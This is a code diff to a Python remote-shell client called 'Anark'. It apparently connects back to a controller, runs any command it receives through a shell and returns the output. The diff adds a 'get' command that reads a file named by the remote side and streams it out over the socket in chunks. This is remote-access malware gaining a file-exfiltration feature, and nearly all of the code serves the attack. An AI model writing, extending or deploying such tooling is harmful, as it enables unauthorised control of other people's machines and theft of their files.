@@ -6,6 +6,7 @@ from subprocess import Popen, PIPE
 import re
 import os
 import getpass
+import math
 
 
 class Anark:
@@ -40,6 +41,26 @@ class Anark:
         data = struct.pack('Q', len(data)) + data
         self.sock.send(data)
 
+    def send_file(self, src: str):
+        if os.path.isfile(src):
+            size = os.path.getsize(src)
+            packages = math.ceil(size/self.chunk)
+            self.sock.send(f"{size}-{packages}".encode('utf-8'))
+
+            self.sock.recv(2)
+            with open(src, 'rb') as file:
+                while True:
+                    response = file.read(self.chunk)
+                    self.send_data(response)
+
+                    state = self.sock.recv(2).decode('utf-8')
+                    if state == "1":
+                        break
+            file.close()
+
+        else:
+            self.sock.send("0-0".encode('utf-8'))
+
     def shell(self):
         user = getpass.getuser()
         directory = os.getcwd()
@@ -71,6 +92,11 @@ class Anark:
                     self.sock.send(f"1Path \"{path}\" not found"
                                    .encode('utf-8'))
 
+            elif re.match(r'^get\s+(".*?"|\S+)\s+(".*?"|\S+)', request):
+                match = re.match(r'^get\s+(".*?"|\S+)\s+(".*?"|\S+)', request)
+                src = match.group(1).lstrip('"').rstrip('"')
+                self.send_file(src)
+
             else:
                 out = Popen(request, shell=PIPE, stdin=PIPE, stdout=PIPE,
                             stderr=PIPE)
@@ -80,6 +106,7 @@ class Anark:
                 i = 0
                 while i < len(stdout):
                     self.send_data(stdout[i:i+self.chunk])
+                    sleep(0.05)
                     i += self.chunk
 
 
